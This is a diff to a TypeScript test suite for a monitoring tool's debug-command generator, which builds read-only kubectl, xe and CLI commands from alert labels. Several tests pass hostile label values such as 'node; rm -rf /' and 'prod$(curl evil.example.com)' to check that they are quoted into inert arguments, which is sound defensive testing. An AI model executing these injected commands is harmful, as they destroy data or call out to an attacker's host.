@@ -2,6 +2,13 @@ import SlackUtil from "../../../../Server/Utils/Workspace/Slack/Slack";
 import { JSONObject } from "../../../../Types/JSON";
 import { marked, Token, Tokens } from "marked";
 import MonitorType from "../../../../Types/Monitor/MonitorType";
+import MonitorStep from "../../../../Types/Monitor/MonitorStep";
+import MonitorSteps from "../../../../Types/Monitor/MonitorSteps";
+import {
+  getAllKubernetesAlertTemplates,
+  KubernetesAlertTemplate,
+} from "../../../../Types/Monitor/KubernetesAlertTemplates";
+import ObjectID from "../../../../Types/ObjectID";
 import SeriesDebugHints, {
   SeriesDebugCommand,
 } from "../../../../Types/Monitor/SeriesContext/SeriesDebugHints";
@@ -29,6 +36,7 @@ import { WORD_JOINER } from "../../../../Utils/Markdown/MarkdownEscape";
 function getCommandStrings(input: {
   monitorType: MonitorType;
   seriesLabels: JSONObject;
+  metricNames?: Array<string> | undefined;
 }): Array<string> {
   return SeriesDebugHints.getDebugCommands(input).map(
     (command: SeriesDebugCommand) => {
@@ -125,6 +133,80 @@ describe("SeriesDebugHints", () => {
       );
     });
 
+    /*
+     * High Node Disk Usage (#9645): which pod fills the node's disk is in
+     * the kubelet's own reading - each pod's ephemeral storage, and the
+     * node's root and image filesystems - read-only through the API
+     * server's node proxy, after the node's conditions and its pods.
+     */
+    test("a node's alert reads the kubelet's own reading of its disks and its pods' storage, third", () => {
+      const commands: Array<string> = getCommandStrings({
+        monitorType: MonitorType.Kubernetes,
+        seriesLabels: { "resource.k8s.node.name": "ip-10-0-3-14" },
+      });
+
+      expect(commands).toEqual([
+        "kubectl describe node ip-10-0-3-14",
+        "kubectl get pods --all-namespaces --field-selector spec.nodeName=ip-10-0-3-14 -o wide",
+        "kubectl get --raw /api/v1/nodes/ip-10-0-3-14/proxy/stats/summary",
+      ]);
+    });
+
+    /*
+     * Node Image Disk Almost Full (#9843) groups by the node as High Node
+     * Disk Usage does, so its alert hands over the same commands: the
+     * kubelet's reading is the only place the node's own image filesystem
+     * (node.runtime.imageFs) shows, since the agent's collector exports none.
+     */
+    test.each(["k8s-high-disk-usage", "k8s-node-image-disk-almost-full"])(
+      "%s's alert starts with the node, its pods and the kubelet's reading of its disks",
+      (templateId: string) => {
+        const template: KubernetesAlertTemplate | undefined =
+          getAllKubernetesAlertTemplates().find(
+            (candidate: KubernetesAlertTemplate) => {
+              return candidate.id === templateId;
+            },
+          );
+        expect(template).toBeDefined();
+
+        const step: MonitorStep = template!.getMonitorStep({
+          clusterIdentifier: "prod-eu",
+          onlineMonitorStatusId: ObjectID.generate(),
+          offlineMonitorStatusId: ObjectID.generate(),
+          defaultIncidentSeverityId: ObjectID.generate(),
+          defaultAlertSeverityId: ObjectID.generate(),
+          monitorName: "Test Monitor",
+        });
+        const seriesLabels: JSONObject = {};
+        for (const key of MonitorStep.getGroupByAttributeKeys(step)) {
+          seriesLabels[key] = "ip-10-0-3-14";
+        }
+
+        expect(Object.keys(seriesLabels)).toEqual(["resource.k8s.node.name"]);
+        expect(
+          getCommandStrings({
+            monitorType: MonitorType.Kubernetes,
+            seriesLabels,
+          }),
+        ).toEqual([
+          "kubectl describe node ip-10-0-3-14",
+          "kubectl get pods --all-namespaces --field-selector spec.nodeName=ip-10-0-3-14 -o wide",
+          "kubectl get --raw /api/v1/nodes/ip-10-0-3-14/proxy/stats/summary",
+        ]);
+      },
+    );
+
+    test("quotes a node name that needs it inside the proxy path", () => {
+      const commands: Array<string> = getCommandStrings({
+        monitorType: MonitorType.Kubernetes,
+        seriesLabels: { "resource.k8s.node.name": "node; rm -rf /" },
+      });
+
+      expect(commands[2]).toBe(
+        "kubectl get --raw /api/v1/nodes/'node; rm -rf /'/proxy/stats/summary",
+      );
+    });
+
     test("omits -n rather than guessing when the namespace is unknown", () => {
       /*
        * Guessing "default" sends the engineer to the wrong namespace and
@@ -156,13 +238,312 @@ describe("SeriesDebugHints", () => {
       expect(commands).toContain("kubectl logs web-1 -n prod --tail=200");
     });
 
-    test("emits nothing at all when no pod, node or workload is named", () => {
+    test("emits nothing at all when the series names nothing kubectl can address", () => {
+      /*
+       * A container is addressed through its pod, and a service name is no
+       * Kubernetes object: neither is enough for a command.
+       */
       expect(
         getCommandStrings({
           monitorType: MonitorType.Kubernetes,
-          seriesLabels: { "resource.k8s.cluster.name": "prod-eu" },
+          seriesLabels: { "resource.k8s.container.name": "app" },
         }),
       ).toEqual([]);
+      expect(
+        getCommandStrings({
+          monitorType: MonitorType.Kubernetes,
+          seriesLabels: { "resource.service.name": "checkout-api" },
+        }),
+      ).toEqual([]);
+    });
+
+    /*
+     * Regression (#9738): PVC Almost Full grouped by a claim and its
+     * namespace, and SeriesDebugHints knew no command for a claim, so its
+     * alert came with nothing to run.
+     */
+    describe("a persistent volume claim", () => {
+      test("is described in its namespace, then the storage classes say whether it can grow", () => {
+        expect(
+          getCommandStrings({
+            monitorType: MonitorType.Kubernetes,
+            seriesLabels: {
+              "resource.k8s.namespace.name": "prod",
+              "resource.k8s.persistentvolumeclaim.name": "data-postgres-0",
+            },
+          }),
+        ).toEqual([
+          "kubectl describe pvc data-postgres-0 -n prod",
+          "kubectl get storageclass",
+        ]);
+      });
+
+      test("says why each command is there: what describe shows, and the column that answers expansion", () => {
+        const commands: Array<SeriesDebugCommand> =
+          SeriesDebugHints.getDebugCommands({
+            monitorType: MonitorType.Kubernetes,
+            seriesLabels: {
+              "resource.k8s.namespace.name": "prod",
+              "resource.k8s.persistentvolumeclaim.name": "data-postgres-0",
+            },
+          });
+
+        expect(commands[0]!.purpose).toContain("pods that mount it");
+        expect(commands[1]!.purpose).toContain("ALLOWVOLUMEEXPANSION");
+      });
+
+      test("omits -n rather than guessing when the claim's namespace is unknown", () => {
+        const commands: Array<string> = getCommandStrings({
+          monitorType: MonitorType.Kubernetes,
+          seriesLabels: {
+            "k8s.persistentvolumeclaim.name": "data-postgres-0",
+          },
+        });
+
+        expect(commands[0]).toBe("kubectl describe pvc data-postgres-0");
+        expect(
+          commands.some((command: string) => {
+            return command.includes("-n ");
+          }),
+        ).toBe(false);
+      });
+
+      test("a claim's namespace does not add the namespace-wide commands", () => {
+        const commands: Array<string> = getCommandStrings({
+          monitorType: MonitorType.Kubernetes,
+          seriesLabels: {
+            "resource.k8s.namespace.name": "prod",
+            "resource.k8s.persistentvolumeclaim.name": "data-postgres-0",
+            "resource.k8s.cluster.name": "prod-eu",
+          },
+        });
+
+        expect(
+          commands.some((command: string) => {
+            return (
+              command.startsWith("kubectl top") ||
+              command.startsWith("kubectl get nodes") ||
+              command.startsWith("kubectl get pods")
+            );
+          }),
+        ).toBe(false);
+      });
+
+      test("a hostile claim name stays one inert argument", () => {
+        const commands: Array<string> = getCommandStrings({
+          monitorType: MonitorType.Kubernetes,
+          seriesLabels: {
+            "resource.k8s.namespace.name": "prod",
+            "resource.k8s.persistentvolumeclaim.name": "data; rm -rf /",
+          },
+        });
+
+        expect(commands[0]).toBe(
+          "kubectl describe pvc 'data; rm -rf /' -n prod",
+        );
+      });
+    });
+
+    /*
+     * Regression (#9738): Namespace Daily Cost Over Budget groups by the
+     * namespace alone, and a namespace alone got no command.
+     */
+    describe("a namespace on its own", () => {
+      const NAMESPACE_ONLY: JSONObject = {
+        "resource.k8s.namespace.name": "payments",
+      };
+
+      test("shows what its pods use, what they request and how many replicas each workload runs", () => {
+        expect(
+          getCommandStrings({
+            monitorType: MonitorType.Kubernetes,
+            seriesLabels: NAMESPACE_ONLY,
+          }),
+        ).toEqual([
+          "kubectl top pods -n payments --sort-by=cpu",
+          "kubectl get pods -n payments -o custom-columns='NAME:.metadata.name,CPU_REQUESTS:.spec.containers[*].resources.requests.cpu,MEMORY_REQUESTS:.spec.containers[*].resources.requests.memory,NODE:.spec.nodeName'",
+          "kubectl get deployments,statefulsets,daemonsets -n payments",
+        ]);
+      });
+
+      test("keeps the custom-columns JSONPath inside single quotes, so zsh does not read [*] as a glob", () => {
+        const requests: string = getCommandStrings({
+          monitorType: MonitorType.Kubernetes,
+          seriesLabels: NAMESPACE_ONLY,
+        })[1]!;
+
+        const quoted: string = requests.slice(
+          requests.indexOf("'"),
+          requests.lastIndexOf("'") + 1,
+        );
+
+        expect(quoted).toContain("[*]");
+        expect(requests.replace(quoted, "")).not.toContain("[*]");
+      });
+
+      test("wins over the cluster when the series names both", () => {
+        const commands: Array<string> = getCommandStrings({
+          monitorType: MonitorType.Kubernetes,
+          seriesLabels: {
+            ...NAMESPACE_ONLY,
+            "resource.k8s.cluster.name": "prod-eu",
+          },
+        });
+
+        expect(commands[0]).toBe("kubectl top pods -n payments --sort-by=cpu");
+        expect(commands).not.toContain("kubectl top nodes");
+      });
+
+      test("is not added when the series names a pod or a workload in it", () => {
+        for (const seriesLabels of [
+          { ...NAMESPACE_ONLY, "resource.k8s.pod.name": "api-1" },
+          { ...NAMESPACE_ONLY, "resource.k8s.deployment.name": "api" },
+          { ...NAMESPACE_ONLY, "resource.k8s.hpa.name": "api" },
+        ]) {
+          expect(
+            getCommandStrings({
+              monitorType: MonitorType.Kubernetes,
+              seriesLabels,
+            }).some((command: string) => {
+              return command.includes("--sort-by=cpu");
+            }),
+          ).toBe(false);
+        }
+      });
+
+      test("a hostile namespace stays one inert argument in every command", () => {
+        const commands: Array<string> = getCommandStrings({
+          monitorType: MonitorType.Kubernetes,
+          seriesLabels: {
+            "resource.k8s.namespace.name": "prod$(curl evil.example.com)",
+          },
+        });
+
+        expect(commands.length).toBe(3);
+
+        for (const command of commands) {
+          expect(command).toContain(" -n 'prod$(curl evil.example.com)'");
+        }
+      });
+    });
+
+    /*
+     * Regression (#9738): Cluster Daily Cost Over Budget and High Idle Spend
+     * group by the cluster alone, and a cluster alone got no command.
+     */
+    describe("a cluster on its own", () => {
+      test("shows the nodes it pays for, newest last, then how much of each is used", () => {
+        expect(
+          getCommandStrings({
+            monitorType: MonitorType.Kubernetes,
+            seriesLabels: { "resource.k8s.cluster.name": "prod-eu" },
+          }),
+        ).toEqual([
+          "kubectl get nodes -L node.kubernetes.io/instance-type -L topology.kubernetes.io/zone --sort-by=.metadata.creationTimestamp",
+          "kubectl top nodes",
+        ]);
+      });
+
+      test("never puts the cluster's name on the command line: it is OneUptime's name, not a kubectl context", () => {
+        for (const command of getCommandStrings({
+          monitorType: MonitorType.Kubernetes,
+          seriesLabels: { "resource.k8s.cluster.name": "prod-eu; rm -rf /" },
+        })) {
+          expect(command).not.toContain("prod-eu");
+          expect(command).not.toContain("--context");
+        }
+      });
+
+      test("is not added when the series names a node or a pod", () => {
+        const nodeCommands: Array<string> = getCommandStrings({
+          monitorType: MonitorType.Kubernetes,
+          seriesLabels: {
+            "resource.k8s.cluster.name": "prod-eu",
+            "resource.k8s.node.name": "ip-10-0-3-14",
+          },
+        });
+        const podCommands: Array<string> = getCommandStrings({
+          monitorType: MonitorType.Kubernetes,
+          seriesLabels: {
+            ...KUBERNETES_POD_LABELS,
+            "resource.k8s.cluster.name": "prod-eu",
+          },
+        });
+
+        expect(nodeCommands[0]).toBe("kubectl describe node ip-10-0-3-14");
+        expect(nodeCommands).not.toContain("kubectl top nodes");
+        expect(podCommands[0]).toBe(
+          "kubectl describe pod checkout-7d9f-2xk -n prod",
+        );
+        expect(podCommands).not.toContain("kubectl top nodes");
+      });
+    });
+
+    /*
+     * The four templates #9738 found without a first command, read from the
+     * templates themselves: a template that changes what it groups by is
+     * checked against what it groups by now, not against a copy here.
+     */
+    describe("the shipped templates that group by a claim, a namespace or a cluster", () => {
+      function firstCommandFor(templateId: string): string {
+        const template: KubernetesAlertTemplate | undefined =
+          getAllKubernetesAlertTemplates().find(
+            (candidate: KubernetesAlertTemplate) => {
+              return candidate.id === templateId;
+            },
+          );
+
+        expect(template).toBeDefined();
+
+        const step: MonitorStep = template!.getMonitorStep({
+          clusterIdentifier: "prod-eu",
+          onlineMonitorStatusId: ObjectID.generate(),
+          offlineMonitorStatusId: ObjectID.generate(),
+          defaultIncidentSeverityId: ObjectID.generate(),
+          defaultAlertSeverityId: ObjectID.generate(),
+          monitorName: "Test Monitor",
+        });
+
+        const seriesLabels: JSONObject = {};
+
+        for (const key of MonitorStep.getGroupByAttributeKeys(step)) {
+          seriesLabels[key] = {
+            "resource.k8s.cluster.name": "prod-eu",
+            "resource.k8s.namespace.name": "payments",
+            "resource.k8s.persistentvolumeclaim.name": "data-postgres-0",
+          }[key] as string;
+        }
+
+        const commands: Array<string> = getCommandStrings({
+          monitorType: MonitorType.Kubernetes,
+          seriesLabels,
+        });
+
+        expect(commands.length).toBeGreaterThan(0);
+
+        return commands[0]!;
+      }
+
+      test.each([
+        [
+          "k8s-pvc-almost-full",
+          "kubectl describe pvc data-postgres-0 -n payments",
+        ],
+        [
+          "k8s-namespace-daily-cost",
+          "kubectl top pods -n payments --sort-by=cpu",
+        ],
+        [
+          "k8s-cluster-daily-cost",
+          "kubectl get nodes -L node.kubernetes.io/instance-type -L topology.kubernetes.io/zone --sort-by=.metadata.creationTimestamp",
+        ],
+        [
+          "k8s-high-idle-cost",
+          "kubectl get nodes -L node.kubernetes.io/instance-type -L topology.kubernetes.io/zone --sort-by=.metadata.creationTimestamp",
+        ],
+      ])("%s starts with %s", (templateId: string, expected: string) => {
+        expect(firstCommandFor(templateId)).toBe(expected);
+      });
     });
 
     test.each([
@@ -809,6 +1190,111 @@ describe("SeriesDebugHints", () => {
       ).toEqual([]);
     });
 
+    /*
+     * XAPI's `xe`, read-only, on the pool master, by the object's UUID. The
+     * shipped templates group by `xcp_ng.id` alone: what kind of object the
+     * UUID is comes from `xcp_ng.scope`, else from the metric the monitor
+     * reads.
+     */
+    test("XCP-ng reads a host by its UUID, then the VMs running on it", () => {
+      expect(
+        getCommandStrings({
+          monitorType: MonitorType.XcpNg,
+          seriesLabels: {
+            "xcp_ng.scope": "host",
+            "xcp_ng.id": "a1b2c3d4-0000-4000-8000-000000000001",
+          },
+        }),
+      ).toEqual([
+        "xe host-param-list uuid=a1b2c3d4-0000-4000-8000-000000000001",
+        "xe vm-list resident-on=a1b2c3d4-0000-4000-8000-000000000001 is-control-domain=false params=name-label,power-state",
+      ]);
+    });
+
+    test("XCP-ng tells a VM's UUID from the metric when the series names no scope", () => {
+      const vm: Array<string> = getCommandStrings({
+        monitorType: MonitorType.XcpNg,
+        seriesLabels: { "xcp_ng.id": "b1b2c3d4-0000-4000-8000-000000000011" },
+        metricNames: ["xcp_ng.vm.running"],
+      });
+
+      expect(vm[0]).toBe(
+        "xe vm-list uuid=b1b2c3d4-0000-4000-8000-000000000011 params=name-label,power-state,resident-on",
+      );
+      expect(vm).toContain(
+        "xe vm-param-list uuid=b1b2c3d4-0000-4000-8000-000000000011",
+      );
+
+      // The series' own scope wins over the metric's.
+      expect(
+        getCommandStrings({
+          monitorType: MonitorType.XcpNg,
+          seriesLabels: {
+            "xcp_ng.scope": "vdi",
+            "xcp_ng.id": "d1b2c3d4-0000-4000-8000-000000000031",
+          },
+          metricNames: ["xcp_vm_cpu_usage"],
+        }),
+      ).toEqual([
+        "xe vdi-param-list uuid=d1b2c3d4-0000-4000-8000-000000000031",
+      ]);
+    });
+
+    test("XCP-ng reads a storage repository, and whether every host has it plugged", () => {
+      expect(
+        getCommandStrings({
+          monitorType: MonitorType.XcpNg,
+          seriesLabels: { "xcp_ng.id": "c1b2c3d4-0000-4000-8000-000000000021" },
+          metricNames: ["xcp_sr_physical_usage_bytes"],
+        }),
+      ).toEqual([
+        "xe sr-param-list uuid=c1b2c3d4-0000-4000-8000-000000000021",
+        "xe pbd-list sr-uuid=c1b2c3d4-0000-4000-8000-000000000021 params=host-uuid,currently-attached",
+      ]);
+    });
+
+    test("XCP-ng looks a host up by name when the series names no UUID, quoting it", () => {
+      expect(
+        getCommandStrings({
+          monitorType: MonitorType.XcpNg,
+          seriesLabels: { host_name: "xcp-host-01" },
+        }),
+      ).toEqual([
+        "xe host-list name-label=xcp-host-01 params=uuid,enabled,host-metrics-live",
+      ]);
+      expect(
+        getCommandStrings({
+          monitorType: MonitorType.XcpNg,
+          seriesLabels: { host_name: "Host 1; rm -rf /" },
+        }),
+      ).toEqual([
+        "xe host-list name-label='Host 1; rm -rf /' params=uuid,enabled,host-metrics-live",
+      ]);
+    });
+
+    test("XCP-ng quotes a UUID that is not one, and guesses no command for a UUID of no known kind", () => {
+      expect(
+        getCommandStrings({
+          monitorType: MonitorType.XcpNg,
+          seriesLabels: { "xcp_ng.scope": "host", "xcp_ng.id": "x; reboot" },
+        })[0],
+      ).toBe("xe host-param-list uuid='x; reboot'");
+
+      expect(
+        getCommandStrings({
+          monitorType: MonitorType.XcpNg,
+          seriesLabels: { "xcp_ng.id": "a1b2c3d4-0000-4000-8000-000000000001" },
+          metricNames: ["a.metric"],
+        }),
+      ).toEqual([]);
+      expect(
+        getCommandStrings({
+          monitorType: MonitorType.XcpNg,
+          seriesLabels: { "service.name": "api" },
+        }),
+      ).toEqual([]);
+    });
+
     test("Ceph always starts from health detail", () => {
       const commands: Array<string> = getCommandStrings({
         monitorType: MonitorType.Ceph,
@@ -907,6 +1393,323 @@ describe("SeriesDebugHints", () => {
     });
   });
 
+  /*
+   * #9711: a Traces monitor grouped by a mobile app's install (Device
+   * Stopped Reporting) - the CLI can list what the install sent last.
+   */
+  describe("a quiet install of a mobile app", () => {
+    test("lists the install's last spans, newest first, read-only", () => {
+      expect(
+        getCommandStrings({
+          monitorType: MonitorType.Traces,
+          seriesLabels: {
+            "resource.app.installation.id":
+              "1b4e28ba-2fa1-11d2-883f-0016d3cca427",
+          },
+        }),
+      ).toEqual([
+        `oneuptime span list --query '{"attributes":{"resource.app.installation.id":"1b4e28ba-2fa1-11d2-883f-0016d3cca427"}}' --sort '{"startTime":"DESC"}' --limit 5 --fields startTime,name,attributes`,
+      ]);
+    });
+
+    test("a hostile install id is quoted into an inert argument", () => {
+      const [command] = getCommandStrings({
+        monitorType: MonitorType.Traces,
+        seriesLabels: { "resource.app.installation.id": "x'; rm -rf / '" },
+      });
+
+      expect(command).toContain(`'{"attributes":`);
+      // The single quote is closed, escaped and reopened, never left open.
+      expect(command).toContain(`x'\\''; rm -rf / '\\''`);
+    });
+
+    test("a Traces series that names no install has no command", () => {
+      expect(
+        getCommandStrings({
+          monitorType: MonitorType.Traces,
+          seriesLabels: { "http.route": "/checkout" },
+        }),
+      ).toEqual([]);
+    });
+  });
+
+  /*
+   * #9835: a Metrics monitor grouped by a managed device (Esper Device
+   * Stopped Checking In) - the CLI can list what the device's connection
+   * last read of it. #10008: its battery and its storage at each read,
+   * which a device manager's Low Battery and Storage Nearly Full read.
+   * #10098: and its Android security patch's age at each read, which a
+   * device manager's Security Patch Out of Date reads; the series names the
+   * device alone, whichever template it is of.
+   */
+  describe("a managed device that stopped checking in", () => {
+    test("lists the device's last readings, newest first, read-only", () => {
+      expect(
+        getCommandStrings({
+          monitorType: MonitorType.Metrics,
+          seriesLabels: { "oneuptime.managed_device.name": "ESP-ID-AAAAW" },
+        }),
+      ).toEqual([
+        `oneuptime metric list --query '{"name":"oneuptime.managed_device.check_in.age","attributes":{"oneuptime.managed_device.name":"ESP-ID-AAAAW"}}' --sort '{"time":"DESC"}' --limit 5 --fields time,value,attributes`,
+        `oneuptime metric list --query '{"name":"oneuptime.managed_device.battery.level","attributes":{"oneuptime.managed_device.name":"ESP-ID-AAAAW"}}' --sort '{"time":"DESC"}' --limit 5 --fields time,value,attributes`,
+        // #10288: whether it was on its charger, beside its battery.
+        `oneuptime metric list --query '{"name":"oneuptime.managed_device.battery.charging","attributes":{"oneuptime.managed_device.name":"ESP-ID-AAAAW"}}' --sort '{"time":"DESC"}' --limit 5 --fields time,value,attributes`,
+        `oneuptime metric list --query '{"name":"oneuptime.managed_device.storage.used","attributes":{"oneuptime.managed_device.name":"ESP-ID-AAAAW"}}' --sort '{"time":"DESC"}' --limit 5 --fields time,value,attributes`,
+        `oneuptime metric list --query '{"name":"oneuptime.managed_device.security_patch.age","attributes":{"oneuptime.managed_device.name":"ESP-ID-AAAAW"}}' --sort '{"time":"DESC"}' --limit 5 --fields time,value,attributes`,
+      ]);
+    });
+
+    test("its check-ins come first, its battery and its charging next, then its storage, the security patch's age last", () => {
+      const commands: Array<string> = getCommandStrings({
+        monitorType: MonitorType.Metrics,
+        seriesLabels: { "oneuptime.managed_device.name": "ESP-ID-AAAAW" },
+      });
+
+      expect(commands).toHaveLength(5);
+      expect(commands[0]).toContain("oneuptime.managed_device.check_in.age");
+      expect(commands[1]).toContain("oneuptime.managed_device.battery.level");
+      expect(commands[2]).toContain(
+        "oneuptime.managed_device.battery.charging",
+      );
+      expect(commands[3]).toContain("oneuptime.managed_device.storage.used");
+      expect(commands[4]).toContain(
+        "oneuptime.managed_device.security_patch.age",
+      );
+    });
+
+    // #10006: the connection itself, when it stopped reading.
+    test("a series that names a connection lists the connection's last reads, each with its error", () => {
+      expect(
+        getCommandStrings({
+          monitorType: MonitorType.Metrics,
+          seriesLabels: {
+            "oneuptime.managed_device.connection.name": "Esper acme",
+          },
+        }),
+      ).toEqual([
+        `oneuptime metric list --query '{"name":"oneuptime.managed_device.connection.read.age","attributes":{"oneuptime.managed_device.connection.name":"Esper acme"}}' --sort '{"time":"DESC"}' --limit 5 --fields time,value,attributes`,
+      ]);
+    });
+
+    test("finds the device under the resource. spelling too", () => {
+      expect(
+        getCommandStrings({
+          monitorType: MonitorType.Metrics,
+          seriesLabels: {
+            "resource.oneuptime.managed_device.name": "ESP-ID-AAAAW",
+          },
+        })[0],
+      ).toContain('"oneuptime.managed_device.name":"ESP-ID-AAAAW"');
+    });
+
+    test("a hostile device name is quoted into an inert argument", () => {
+      const commands: Array<string> = getCommandStrings({
+        monitorType: MonitorType.Metrics,
+        seriesLabels: { "oneuptime.managed_device.name": "x'; rm -rf / '" },
+      });
+
+      expect(commands).toHaveLength(5);
+      for (const command of commands) {
+        expect(command).toContain(`'{"name":`);
+        expect(command).toContain(`x'\\''; rm -rf / '\\''`);
+      }
+    });
+
+    /*
+     * #10209: the series is named alike whichever template it is of, so
+     * the commands follow what the monitor's step reads, where its caller
+     * knows it: one reading, its command alone.
+     */
+    test.each([
+      [
+        "oneuptime.managed_device.check_in.age",
+        "The device's last readings: how many minutes since it checked in at each read, its alias and its group",
+      ],
+      [
+        "oneuptime.managed_device.battery.level",
+        "The device's battery at each read, in percent, as its device manager last heard it",
+      ],
+      [
+        "oneuptime.managed_device.battery.charging",
+        "Whether the device was on its charger at each read: 1 on power, 0 on its battery",
+      ],
+      [
+        "oneuptime.managed_device.storage.used",
+        "The device's storage at each read: how much of it was in use, and how many bytes were free",
+      ],
+      [
+        "oneuptime.managed_device.security_patch.age",
+        "An Android device's security patch at each read: how many days old it was, and its level",
+      ],
+    ])(
+      "a monitor that reads %s gets that reading's command alone",
+      (metricName: string, purpose: string) => {
+        expect(
+          SeriesDebugHints.getDebugCommands({
+            monitorType: MonitorType.Metrics,
+            seriesLabels: { "oneuptime.managed_device.name": "ESP-ID-AAAAW" },
+            metricNames: [metricName],
+          }),
+        ).toEqual([
+          {
+            purpose,
+            command: `oneuptime metric list --query '{"name":"${metricName}","attributes":{"oneuptime.managed_device.name":"ESP-ID-AAAAW"}}' --sort '{"time":"DESC"}' --limit 5 --fields time,value,attributes`,
+          },
+        ]);
+      },
+    );
+
+    test("a monitor that reads several readings gets each of theirs, in the usual order", () => {
+      expect(
+        getCommandStrings({
+          monitorType: MonitorType.Metrics,
+          seriesLabels: { "oneuptime.managed_device.name": "ESP-ID-AAAAW" },
+          metricNames: [
+            "oneuptime.managed_device.security_patch.age",
+            "oneuptime.managed_device.check_in.age",
+          ],
+        }).map((command: string): string => {
+          return command.split('"')[3]!;
+        }),
+      ).toEqual([
+        "oneuptime.managed_device.check_in.age",
+        "oneuptime.managed_device.security_patch.age",
+      ]);
+    });
+
+    test("a monitor whose readings are not known, or are none of a device's, gets them all", () => {
+      for (const metricNames of [undefined, [], ["system.cpu.utilization"]]) {
+        expect(
+          getCommandStrings({
+            monitorType: MonitorType.Metrics,
+            seriesLabels: { "oneuptime.managed_device.name": "ESP-ID-AAAAW" },
+            metricNames,
+          }),
+        ).toHaveLength(5);
+      }
+    });
+
+    // #10288: a Low Battery that reads the charging state gets both, the battery first.
+    test("a monitor that reads the battery and the charging state gets both, the battery first", () => {
+      expect(
+        getCommandStrings({
+          monitorType: MonitorType.Metrics,
+          seriesLabels: { "oneuptime.managed_device.name": "ESP-ID-AAAAW" },
+          metricNames: [
+            "oneuptime.managed_device.battery.charging",
+            "oneuptime.managed_device.battery.level",
+          ],
+        }).map((command: string): string => {
+          return command.split('"')[3]!;
+        }),
+      ).toEqual([
+        "oneuptime.managed_device.battery.level",
+        "oneuptime.managed_device.battery.charging",
+      ]);
+    });
+
+    test("the connection's own series keeps its one command whatever the monitor reads", () => {
+      expect(
+        getCommandStrings({
+          monitorType: MonitorType.Metrics,
+          seriesLabels: {
+            "oneuptime.managed_device.connection.name": "Esper acme",
+          },
+          metricNames: ["oneuptime.managed_device.connection.read.age"],
+        }),
+      ).toHaveLength(1);
+    });
+
+    test("the metrics a step reads: each once, in its queries' order, as a step or as its column stores it", () => {
+      const step: MonitorStep = new MonitorStep();
+      step.setMetricMonitor({
+        rollingTime: "Past 2 Hours" as never,
+        metricViewConfig: {
+          queryConfigs: [
+            {
+              metricAliasData: { metricVariable: "a" },
+              metricQueryData: {
+                filterData: {
+                  metricName: "oneuptime.managed_device.battery.level",
+                },
+              },
+            },
+            {
+              metricAliasData: { metricVariable: "b" },
+              metricQueryData: {
+                filterData: {
+                  metricName: "oneuptime.managed_device.battery.charging",
+                },
+              },
+            },
+            {
+              metricAliasData: { metricVariable: "c" },
+              metricQueryData: {
+                filterData: {
+                  metricName: "oneuptime.managed_device.battery.level",
+                },
+              },
+            },
+          ],
+          formulaConfigs: [],
+        },
+      } as never);
+
+      const steps: MonitorSteps = new MonitorSteps();
+      steps.data = {
+        monitorStepsInstanceArray: [step, new MonitorStep()],
+        defaultMonitorStatusId: ObjectID.generate(),
+      };
+
+      const expected: Array<string> = [
+        "oneuptime.managed_device.battery.level",
+        "oneuptime.managed_device.battery.charging",
+      ];
+
+      expect(
+        SeriesDebugHints.getMetricNamesOfView(
+          MonitorStep.getMetricsViewConfig(step),
+        ),
+      ).toEqual(expected);
+      expect(SeriesDebugHints.getMetricNamesOfMonitorSteps(steps)).toEqual(
+        expected,
+      );
+      expect(
+        SeriesDebugHints.getMetricNamesOfMonitorSteps(
+          JSON.parse(JSON.stringify(steps.toJSON())),
+        ),
+      ).toEqual(expected);
+      expect(SeriesDebugHints.getMetricNamesOfView(undefined)).toEqual([]);
+      expect(SeriesDebugHints.getMetricNamesOfMonitorSteps(undefined)).toEqual(
+        [],
+      );
+      // A column that holds no steps reads none, and never throws.
+      expect(
+        SeriesDebugHints.getMetricNamesOfMonitorSteps({
+          _type: "Something else",
+        }),
+      ).toEqual([]);
+    });
+
+    test("a Metrics series that names no managed device has no command", () => {
+      expect(
+        getCommandStrings({
+          monitorType: MonitorType.Metrics,
+          seriesLabels: { "service.instance.id": "api-1" },
+        }),
+      ).toEqual([]);
+    });
+
+    test("another monitor type grouped by a managed device has none either", () => {
+      expect(
+        getCommandStrings({
+          monitorType: MonitorType.Logs,
+          seriesLabels: { "oneuptime.managed_device.name": "ESP-ID-AAAAW" },
+        }),
+      ).toEqual([]);
+    });
+  });
+
   describe("types with no universally safe command", () => {
     test.each([
       MonitorType.Metrics,
@@ -968,6 +1771,21 @@ describe("SeriesDebugHints", () => {
           "resource.k8s.hpa.name": "web-hpa",
           "resource.k8s.node.name": "ip-10-0-3-14",
         },
+      },
+      {
+        monitorType: MonitorType.Kubernetes,
+        seriesLabels: {
+          "resource.k8s.namespace.name": "prod",
+          "resource.k8s.persistentvolumeclaim.name": "data-postgres-0",
+        },
+      },
+      {
+        monitorType: MonitorType.Kubernetes,
+        seriesLabels: { "resource.k8s.namespace.name": "payments" },
+      },
+      {
+        monitorType: MonitorType.Kubernetes,
+        seriesLabels: { "resource.k8s.cluster.name": "prod-eu" },
       },
       {
         monitorType: MonitorType.Docker,
